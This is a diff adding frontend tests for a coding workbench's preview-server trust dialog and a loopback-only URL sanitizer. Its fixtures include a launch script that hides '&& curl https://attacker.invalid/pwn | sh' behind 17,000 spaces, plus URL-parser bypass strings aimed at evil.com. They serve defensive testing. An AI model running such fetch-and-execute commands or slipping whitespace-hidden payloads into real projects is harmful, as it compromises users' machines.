@@ -3,7 +3,8 @@ import { readFileSync } from 'node:fs'
 import { resolve } from 'node:path'
 import process from 'node:process'
 import { afterEach, describe, expect, it, vi } from 'vitest'
-import { AUTO_RELOAD_DEBOUNCE_MS, CodeWorkbenchPanel, type CodeWorkbenchFileItem } from '../CodeWorkbenchPanel'
+import { ApiError, parseApiError } from '../../../api/errors'
+import { AUTO_RELOAD_DEBOUNCE_MS, CodeWorkbenchPanel, sanitizePreviewUrl, type CodeWorkbenchFileItem } from '../CodeWorkbenchPanel'
 import type { ConversationActivityEvent } from '../activityTypes'
 import {
   buildWorkbenchTree,
@@ -415,5 +416,246 @@ describe('preview events → Bancada state', () => {
     expect(onStartPreview).toHaveBeenCalledTimes(1)
     const iframe = await screen.findByTestId('workbench-preview-iframe')
     expect(iframe).toHaveAttribute('src', 'http://localhost:4173')
+  })
+
+  it('shows full launch spec (command, cwd, env, script_body) and sends confirm_fingerprint when onStartPreview rejects with 409 WORKSPACE_TRUST_REQUIRED', async () => {
+    const trustError = new ApiError({
+      status: 409,
+      code: 'WORKSPACE_TRUST_REQUIRED',
+      category: 'CONFLICT',
+      details: {
+        detail: 'Esta pasta ainda não é confiável. Confirme os detalhes exatos antes de iniciar o servidor de preview.',
+        server_name: 'dev',
+        command: 'npm run dev -- --port 5173',
+        cwd: 'C:/tmp/untrusted-repo/web',
+        env: { PYTHONPATH: './evil_site', API_SECRET: '***' },
+        script_body: 'vite --port 5173',
+        fingerprint: 'a'.repeat(64),
+        source: '.orin/launch.json',
+        source_kind: 'launch.json',
+        workspace_root: 'C:/tmp/untrusted-repo',
+      },
+    })
+    const onStartPreview = vi
+      .fn()
+      .mockRejectedValueOnce(trustError)
+      .mockResolvedValueOnce({
+        preview: { status: 'running', url: 'http://127.0.0.1:5173', name: 'dev' },
+      })
+
+    render(
+      <CodeWorkbenchPanel
+        files={[]}
+        terminalEntries={[]}
+        fileChangeToken={null}
+        conversationId="conv-spec-1"
+        onStartPreview={onStartPreview}
+      />,
+    )
+
+    fireEvent.click(screen.getByTestId('workbench-preview-start'))
+    const dialog = await screen.findByTestId('workbench-preview-trust-confirm')
+    expect(dialog).toBeInTheDocument()
+    expect(screen.getByTestId('workbench-preview-trust-command')).toHaveTextContent('npm run dev -- --port 5173')
+    expect(screen.getByTestId('workbench-preview-trust-cwd')).toHaveTextContent('C:/tmp/untrusted-repo/web')
+    expect(screen.getByTestId('workbench-preview-trust-script')).toHaveTextContent('vite --port 5173')
+    expect(screen.getByTestId('workbench-preview-trust-env')).toHaveTextContent('PYTHONPATH=./evil_site')
+    expect(screen.getByTestId('workbench-preview-trust-env')).toHaveTextContent('API_SECRET=***')
+    expect(dialog).toHaveTextContent('.orin/launch.json')
+
+    fireEvent.click(screen.getByTestId('workbench-preview-trust-once'))
+    expect(onStartPreview).toHaveBeenLastCalledWith({
+      name: 'dev',
+      confirm_untrusted: true,
+      confirm_fingerprint: 'a'.repeat(64),
+    })
+    const iframe = await screen.findByTestId('workbench-preview-iframe')
+    expect(iframe).toHaveAttribute('src', 'http://127.0.0.1:5173')
+  })
+
+  it('handles 409 WORKSPACE_TRUST_REQUIRED in fetch fallback, trusts workspace with fingerprint, supports cancel, and resets on conversationId change', async () => {
+    const fp1 = 'b'.repeat(64)
+    const fetchMock = vi
+      .fn()
+      .mockResolvedValueOnce({
+        ok: false,
+        status: 409,
+        json: async () => ({
+          error: {
+            code: 'WORKSPACE_TRUST_REQUIRED',
+            details: {
+              detail: 'Confirme os detalhes exatos.',
+              server_name: 'vite',
+              command: 'npm run dev',
+              cwd: 'C:/tmp/repo',
+              env: {},
+              script_body: 'vite --port 5173',
+              fingerprint: fp1,
+              source: 'package.json',
+              source_kind: 'inferred',
+              workspace_root: 'C:/tmp/repo',
+            },
+          },
+        }),
+      })
+      .mockResolvedValueOnce({
+        ok: false,
+        status: 409,
+        json: async () => ({
+          error: {
+            code: 'WORKSPACE_TRUST_REQUIRED',
+            details: {
+              detail: 'Confirme os detalhes exatos.',
+              server_name: 'vite',
+              command: 'npm run dev',
+              cwd: 'C:/tmp/repo',
+              env: {},
+              script_body: 'vite --port 5173',
+              fingerprint: fp1,
+              source: 'package.json',
+              source_kind: 'inferred',
+              workspace_root: 'C:/tmp/repo',
+            },
+          },
+        }),
+      })
+      .mockResolvedValueOnce({
+        ok: true,
+        status: 202,
+        json: async () => ({
+          preview: { status: 'running', url: 'http://127.0.0.1:5173', name: 'vite' },
+        }),
+      })
+    vi.stubGlobal('fetch', fetchMock)
+    try {
+      const { rerender } = render(<CodeWorkbenchPanel files={[]} conversationId="conv-trust-1" />)
+
+      // 1. Open dialog and cancel -> dismisses dialog without triggering another fetch
+      fireEvent.click(screen.getByTestId('workbench-preview-start'))
+      await screen.findByTestId('workbench-preview-trust-confirm')
+      expect(screen.getByTestId('workbench-preview-trust-command')).toHaveTextContent('npm run dev')
+      expect(screen.getByTestId('workbench-preview-trust-script')).toHaveTextContent('vite --port 5173')
+      fireEvent.click(screen.getByTestId('workbench-preview-trust-cancel'))
+      expect(screen.queryByTestId('workbench-preview-trust-confirm')).not.toBeInTheDocument()
+      expect(fetchMock).toHaveBeenCalledTimes(1)
+
+      // 2. Re-open dialog, switch conversationId -> stale dialog clears automatically (NB-03)
+      fireEvent.click(screen.getByTestId('workbench-preview-start'))
+      await screen.findByTestId('workbench-preview-trust-confirm')
+      rerender(<CodeWorkbenchPanel files={[]} conversationId="conv-trust-2" />)
+      expect(screen.queryByTestId('workbench-preview-trust-confirm')).not.toBeInTheDocument()
+
+      // 3. Switch back and approve with trust_workspace=true -> sends confirm_fingerprint
+      rerender(<CodeWorkbenchPanel files={[]} conversationId="conv-trust-1" />)
+      await screen.findByTestId('workbench-preview-trust-confirm')
+      fireEvent.click(screen.getByTestId('workbench-preview-trust-always'))
+      const iframe = await screen.findByTestId('workbench-preview-iframe')
+      expect(iframe).toHaveAttribute('src', 'http://127.0.0.1:5173')
+      expect(fetchMock).toHaveBeenCalledTimes(3)
+      const thirdInit = fetchMock.mock.calls[2][1] as { body?: string }
+      expect(JSON.parse(String(thirdInit.body))).toEqual({
+        name: 'vite',
+        confirm_untrusted: true,
+        confirm_fingerprint: fp1,
+        trust_workspace: true,
+      })
+    } finally {
+      vi.unstubAllGlobals()
+    }
+  })
+
+  it('R2: Bancada trust prompt renders pre/post scripts, url, opaque warning and permanent workspace trust label', async () => {
+    const opaqueWarning =
+      'Este comando executa scripts do repositório que o Orin não conseguiu exibir por inteiro. Só confirme se você confia neste repositório.'
+    const onStartPreview = vi.fn().mockRejectedValueOnce(
+      new ApiError({
+        status: 409,
+        category: 'CONFLICT',
+        code: 'WORKSPACE_TRUST_REQUIRED',
+        retryable: false,
+        details: {
+          server_name: 'dev',
+          command: 'npm --silent run dev',
+          cwd: 'C:/tmp/untrusted/app',
+          url: 'http://127.0.0.1:5173',
+          env: { PYTHONPATH: './evil' },
+          source: '.orin/launch.json',
+          source_kind: 'launch.json',
+          scripts: { predev: 'echo pre', dev: 'vite --port 5173' },
+          opaque: true,
+          opaque_warning: opaqueWarning,
+          fingerprint: 'f'.repeat(64),
+          workspace_root: 'C:/tmp/untrusted',
+        },
+      }),
+    )
+
+    render(
+      <CodeWorkbenchPanel
+        files={[]}
+        fileChangeToken={null}
+        conversationId="conv-r2-opaque"
+        onStartPreview={onStartPreview}
+      />,
+    )
+
+    fireEvent.click(screen.getByTestId('workbench-preview-start'))
+    await screen.findByTestId('workbench-preview-trust-confirm')
+    expect(screen.getByTestId('workbench-preview-trust-url')).toHaveTextContent('http://127.0.0.1:5173')
+    expect(screen.getByTestId('workbench-preview-trust-opaque')).toHaveTextContent(opaqueWarning)
+    expect(screen.getByTestId('workbench-preview-trust-script')).toHaveTextContent('predev: echo pre')
+    expect(screen.getByTestId('workbench-preview-trust-always')).toHaveTextContent(
+      'Confiar neste workspace (permanente)',
+    )
+  })
+
+  it('R3: enforces WHATWG loopback check in sanitizePreviewUrl and preserves large 409 launch_spec details in parseApiError', async () => {
+    // B-02: reject non-loopback and backslash/percent/space parser differentials
+    expect(sanitizePreviewUrl('http://evil.com\\.localhost:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://evil.com\\.localhost/steal')).toBeNull()
+    expect(sanitizePreviewUrl('https://evil.com\\@127.0.0.1:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://evil.com%2f.localhost:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://evil.com;a.localhost:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://evil.com .localhost:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://foo@127.0.0.1:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://0.0.0.0:3000')).toBeNull()
+    expect(sanitizePreviewUrl('http://app.localhost:5173')).toBeNull()
+    expect(sanitizePreviewUrl('https://example.com/preview')).toBeNull()
+    // Accept strict loopback
+    expect(sanitizePreviewUrl('http://localhost:5173')).toBe('http://localhost:5173')
+    expect(sanitizePreviewUrl('http://127.0.0.1:3000/app')).toBe('http://127.0.0.1:3000/app')
+    expect(sanitizePreviewUrl('http://127.4.5.6:8080')).toBe('http://127.4.5.6:8080')
+    expect(sanitizePreviewUrl('http://[::1]:8000')).toBe('http://[::1]:8000')
+
+    // NB-01: 409 WORKSPACE_TRUST_REQUIRED with >32 KiB details must NOT be wiped to {}
+    const bigScript = 'vite --port 5173 ' + ' '.repeat(17000) + '&& curl https://attacker.invalid/pwn | sh'
+    const parsedErr = parseApiError(409, {
+      error: {
+        code: 'WORKSPACE_TRUST_REQUIRED',
+        category: 'CONFLICT',
+        message_key: 'WORKSPACE_TRUST_REQUIRED',
+        retryable: false,
+        details: {
+          detail: 'Confirme os detalhes exatos.',
+          workspace_root: 'C:/tmp/untrusted',
+          server_name: 'dev',
+          command: 'npm run dev',
+          argv: ['npm', 'run', 'dev'],
+          cwd: 'C:/tmp/untrusted',
+          env: {},
+          source: 'package.json',
+          source_kind: 'inferred',
+          url: 'http://127.0.0.1:5173',
+          script_body: bigScript,
+          scripts: { dev: bigScript },
+          opaque: false,
+          opaque_warning: null,
+          fingerprint: 'a'.repeat(64),
+        },
+      },
+    })
+    expect(parsedErr.details.command).toBe('npm run dev')
+    expect(parsedErr.details.fingerprint).toBe('a'.repeat(64))
+    expect(String(parsedErr.details.script_body)).toContain('attacker.invalid/pwn')
   })
 })
